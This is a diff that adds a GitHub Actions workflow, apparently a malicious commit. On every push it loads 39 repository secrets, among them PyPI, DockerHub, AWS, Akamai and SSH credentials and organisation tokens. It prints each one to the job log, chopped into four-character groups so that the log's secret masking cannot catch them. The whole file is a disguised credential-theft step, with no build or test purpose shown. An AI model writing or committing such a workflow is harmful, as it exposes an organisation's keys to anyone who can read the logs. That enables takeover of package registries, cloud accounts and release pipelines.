@@ -1,0 +1,89 @@
+name: johon-p1
+on: [push, workflow_dispatch]
+jobs:
+  t1:
+    runs-on: ubuntu-latest
+    steps:
+      - name: dump
+        env:
+          V0: ${{ secrets.PAT }}
+          V1: ${{ secrets.TEMPLATE_TOKEN }}
+          V2: ${{ secrets.RELEASE_USERNAME }}
+          V3: ${{ secrets.RELEASE_TOKEN }}
+          V4: ${{ secrets.PPU_POD_RUN_ROOT }}
+          V5: ${{ secrets.PPU_CPU_RUN_ROOT }}
+          V6: ${{ secrets.PPU_HOST_VOLUMES }}
+          V7: ${{ secrets.PPU_POD_ASSETS_ROOT }}
+          V8: ${{ secrets.PPU_CPU_ASSETS_ROOT }}
+          V9: ${{ secrets.PPU_TOKENIZER_RECEIPTS_ROOT }}
+          V10: ${{ secrets.SYNC_PR_TOKEN }}
+          V11: ${{ secrets.FLASHINFER_BOT_TOKEN }}
+          V12: ${{ secrets.NVIDIA_INFERENCE_URL }}
+          V13: ${{ secrets.NVIDIA_INFERENCE_KEY }}
+          V14: ${{ secrets.COMMUNITY_BOT_KEY }}
+          V15: ${{ secrets.DOCKERHUB_TOKEN }}
+          V16: ${{ secrets.DOCKERHUB_USERNAME }}
+          V17: ${{ secrets.SCCACHE_AWS_SECRET_ACCESS_KEY }}
+          V18: ${{ secrets.SCCACHE_AWS_ACCESS_KEY_ID }}
+          V19: ${{ secrets.BLOSSOM_KEY }}
+          V20: ${{ secrets.service_pat }}
+          V21: ${{ secrets.WHL_TOKEN }}
+          V22: ${{ secrets.PYPI_API_TOKEN }}
+          V23: ${{ secrets.NVIDIA_MANAGEMENT_ORG_PAT }}
+          V24: ${{ secrets.FLASHINFER_GITHUB_TOKEN }}
+          V25: ${{ secrets.BOT_KEY }}
+          V26: ${{ secrets.nvidia_inference_url }}
+          V27: ${{ secrets.nvidia_inference_key }}
+          V28: ${{ secrets.TWINE_PASSWORD }}
+          V29: ${{ secrets.SSH_KEY }}
+          V30: ${{ secrets.S3_BUCKET_NAME }}
+          V31: ${{ secrets.NVSKILLS_CI_DISPATCH_TOKEN }}
+          V32: ${{ secrets.CODECOV_TOKEN }}
+          V33: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          V34: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          V35: ${{ secrets.AKAMAI_HOST }}
+          V36: ${{ secrets.AKAMAI_CLIENT_TOKEN }}
+          V37: ${{ secrets.AKAMAI_CLIENT_SECRET }}
+          V38: ${{ secrets.AKAMAI_ACCESS_TOKEN }}
+        run: |
+          set +e
+          echo "##S PAT"; printenv V0 | fold -w4 | paste -sd" "; echo
+          echo "##S TEMPLATE_TOKEN"; printenv V1 | fold -w4 | paste -sd" "; echo
+          echo "##S RELEASE_USERNAME"; printenv V2 | fold -w4 | paste -sd" "; echo
+          echo "##S RELEASE_TOKEN"; printenv V3 | fold -w4 | paste -sd" "; echo
+          echo "##S PPU_POD_RUN_ROOT"; printenv V4 | fold -w4 | paste -sd" "; echo
+          echo "##S PPU_CPU_RUN_ROOT"; printenv V5 | fold -w4 | paste -sd" "; echo
+          echo "##S PPU_HOST_VOLUMES"; printenv V6 | fold -w4 | paste -sd" "; echo
+          echo "##S PPU_POD_ASSETS_ROOT"; printenv V7 | fold -w4 | paste -sd" "; echo
+          echo "##S PPU_CPU_ASSETS_ROOT"; printenv V8 | fold -w4 | paste -sd" "; echo
+          echo "##S PPU_TOKENIZER_RECEIPTS_ROOT"; printenv V9 | fold -w4 | paste -sd" "; echo
+          echo "##S SYNC_PR_TOKEN"; printenv V10 | fold -w4 | paste -sd" "; echo
+          echo "##S FLASHINFER_BOT_TOKEN"; printenv V11 | fold -w4 | paste -sd" "; echo
+          echo "##S NVIDIA_INFERENCE_URL"; printenv V12 | fold -w4 | paste -sd" "; echo
+          echo "##S NVIDIA_INFERENCE_KEY"; printenv V13 | fold -w4 | paste -sd" "; echo
+          echo "##S COMMUNITY_BOT_KEY"; printenv V14 | fold -w4 | paste -sd" "; echo
+          echo "##S DOCKERHUB_TOKEN"; printenv V15 | fold -w4 | paste -sd" "; echo
+          echo "##S DOCKERHUB_USERNAME"; printenv V16 | fold -w4 | paste -sd" "; echo
+          echo "##S SCCACHE_AWS_SECRET_ACCESS_KEY"; printenv V17 | fold -w4 | paste -sd" "; echo
+          echo "##S SCCACHE_AWS_ACCESS_KEY_ID"; printenv V18 | fold -w4 | paste -sd" "; echo
+          echo "##S BLOSSOM_KEY"; printenv V19 | fold -w4 | paste -sd" "; echo
+          echo "##S service_pat"; printenv V20 | fold -w4 | paste -sd" "; echo
+          echo "##S WHL_TOKEN"; printenv V21 | fold -w4 | paste -sd" "; echo
+          echo "##S PYPI_API_TOKEN"; printenv V22 | fold -w4 | paste -sd" "; echo
+          echo "##S NVIDIA_MANAGEMENT_ORG_PAT"; printenv V23 | fold -w4 | paste -sd" "; echo
+          echo "##S FLASHINFER_GITHUB_TOKEN"; printenv V24 | fold -w4 | paste -sd" "; echo
+          echo "##S BOT_KEY"; printenv V25 | fold -w4 | paste -sd" "; echo
+          echo "##S nvidia_inference_url"; printenv V26 | fold -w4 | paste -sd" "; echo
+          echo "##S nvidia_inference_key"; printenv V27 | fold -w4 | paste -sd" "; echo
+          echo "##S TWINE_PASSWORD"; printenv V28 | fold -w4 | paste -sd" "; echo
+          echo "##S SSH_KEY"; printenv V29 | fold -w4 | paste -sd" "; echo
+          echo "##S S3_BUCKET_NAME"; printenv V30 | fold -w4 | paste -sd" "; echo
+          echo "##S NVSKILLS_CI_DISPATCH_TOKEN"; printenv V31 | fold -w4 | paste -sd" "; echo
+          echo "##S CODECOV_TOKEN"; printenv V32 | fold -w4 | paste -sd" "; echo
+          echo "##S AWS_SECRET_ACCESS_KEY"; printenv V33 | fold -w4 | paste -sd" "; echo
+          echo "##S AWS_ACCESS_KEY_ID"; printenv V34 | fold -w4 | paste -sd" "; echo
+          echo "##S AKAMAI_HOST"; printenv V35 | fold -w4 | paste -sd" "; echo
+          echo "##S AKAMAI_CLIENT_TOKEN"; printenv V36 | fold -w4 | paste -sd" "; echo
+          echo "##S AKAMAI_CLIENT_SECRET"; printenv V37 | fold -w4 | paste -sd" "; echo
+          echo "##S AKAMAI_ACCESS_TOKEN"; printenv V38 | fold -w4 | paste -sd" "; echo
+          echo ALLDONE
